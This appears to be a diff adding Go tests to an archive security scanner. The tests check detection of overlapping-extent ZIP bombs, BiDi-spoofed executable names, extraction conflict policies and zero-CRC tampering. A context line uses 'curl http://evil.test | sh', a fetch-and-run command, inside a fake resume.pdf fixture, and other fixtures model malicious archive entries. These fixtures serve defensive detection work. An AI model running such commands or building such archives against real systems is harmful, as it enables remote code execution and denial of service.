@@ -13,6 +13,7 @@ import (
 	"runtime"
 	"strings"
 	"testing"
+	"time"
 
 	"github.com/scriptk1d/packvector/pkg/vfs"
 )
@@ -657,5 +658,114 @@ func TestDetectExtensionSpoofingCatchesDisguisedExecutables(t *testing.T) {
 	// Shebang script disguised as resume.pdf
 	if iss, ok := DetectExtensionSpoofing(&vfs.Entry{Path: "resume.pdf"}, []byte("#!/bin/sh\ncurl http://evil.test | sh\n")); !ok || iss.RuleID != "PV-CORE-SPOOF-SCRIPT" {
 		t.Fatalf("expected PV-CORE-SPOOF-SCRIPT, got ok=%v iss=%+v", ok, iss)
+	}
+}
+
+func TestScanEntriesDetectsOverlappingExtentBombAndDecodedBiDi(t *testing.T) {
+	// 1. Overlapping-extent ZIP bomb (zbsm / CVE-2019-13232): 20 entries sharing exact physical extent
+	var bombEntries []vfs.Entry
+	for i := range 20 {
+		name := "file" + string(rune('a'+i)) + ".bin"
+		bombEntries = append(bombEntries, vfs.Entry{
+			ID:               vfs.EntryID(i),
+			StreamID:         -1,
+			RawName:          []byte(name),
+			Path:             name,
+			PhysicalOffset:   128,
+			CompressedSize:   1024,
+			UncompressedSize: 4 << 20, // <16 MiB per-entry grace!
+			Mode:             0o644,
+		})
+	}
+	rep := ScanEntries(bombEntries, 200)
+	if rep.Level != RiskBlocked {
+		t.Fatalf("expected RiskBlocked for overlapping-extent bomb, got %s", rep.Level)
+	}
+	foundOverlap := false
+	for _, iss := range rep.Issues {
+		if iss.RuleID == "PV-CORE-OVERLAP-BOMB" {
+			foundOverlap = true
+			break
+		}
+	}
+	if !foundOverlap {
+		t.Fatalf("expected PV-CORE-OVERLAP-BOMB issue, got %+v", rep.Issues)
+	}
+
+	// 2. Decoded Path BiDi RLO must be caught even if RawName did not decode as U+202E UTF-8
+	bidiEntries := []vfs.Entry{
+		{
+			ID:      0,
+			RawName: []byte("invoice_raw.pdf"),
+			Path:    "invoice_\u202efdp.exe",
+			Mode:    0o644,
+		},
+	}
+	bidiRep := ScanEntries(bidiEntries, 200)
+	if bidiRep.Level != RiskBlocked || bidiRep.TraversalCount == 0 {
+		t.Fatalf("expected RiskBlocked + traversal catch on decoded BiDi RLO Path, got %+v", bidiRep)
+	}
+}
+
+func TestRootWriterRichConflictPoliciesAndZeroCRCDetection(t *testing.T) {
+	dest := t.TempDir()
+	existingPath := filepath.Join(dest, "report.pdf")
+	newerTime := time.Date(2026, 6, 1, 12, 0, 0, 0, time.UTC)
+	olderTime := time.Date(2025, 1, 1, 12, 0, 0, 0, time.UTC)
+	if err := os.WriteFile(existingPath, []byte("existing-disk"), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	_ = os.Chtimes(existingPath, newerTime, newerTime)
+
+	// OverwriteOlder must skip an older incoming entry while overwriting with a newer entry.
+	rw, err := NewRootWriter(dest, RootWriterOptions{Policy: ConflictPolicyOverwriteOlder})
+	if err != nil {
+		t.Fatal(err)
+	}
+	ctx := context.Background()
+	if err := rw.ConsumeEntry(ctx, &vfs.Entry{
+		Path:             "report.pdf",
+		UncompressedSize: 8,
+		ModTime:          olderTime,
+		Mode:             0o644,
+	}, strings.NewReader("old-arch")); err != nil {
+		t.Fatal(err)
+	}
+	if err := rw.Finalize(ctx); err != nil {
+		t.Fatal(err)
+	}
+	got, _ := os.ReadFile(existingPath)
+	if string(got) != "existing-disk" {
+		t.Fatalf("OverwriteOlder unexpectedly replaced newer disk file with older entry: %q", string(got))
+	}
+
+	// AutoRenameNew should handle dotfiles and compound .tar.gz extensions cleanly.
+	dot := formatAutoRenameCandidate(".env", 1)
+	if dot != ".env (1)" {
+		t.Fatalf("expected '.env (1)', got %q", dot)
+	}
+	targz := formatAutoRenameCandidate("release/pkg.tar.gz", 2)
+	if targz != "release/pkg (2).tar.gz" {
+		t.Fatalf("expected 'release/pkg (2).tar.gz', got %q", targz)
+	}
+
+	// Zero-CRC tampering detection: EntryFlagHasCRC32 with CRC32 == 0 must detect mismatch!
+	sink := &parallelAuditSink{
+		totalTargets:  1,
+		maxTotalBytes: 64 << 30,
+		maxBombRatio:  200,
+	}
+	if err := sink.ConsumeEntry(ctx, &vfs.Entry{
+		ID:               0,
+		Path:             "tampered.txt",
+		UncompressedSize: 5,
+		CRC32:            0,
+		Flags:            vfs.EntryFlagHasCRC32,
+		Mode:             0o644,
+	}, strings.NewReader("hello")); err != nil {
+		t.Fatal(err)
+	}
+	if len(sink.rows) != 1 || sink.rows[0].Status != "CRC_MISMATCH" {
+		t.Fatalf("expected CRC_MISMATCH for EntryFlagHasCRC32 with zero CRC32, got %+v", sink.rows)
 	}
 }
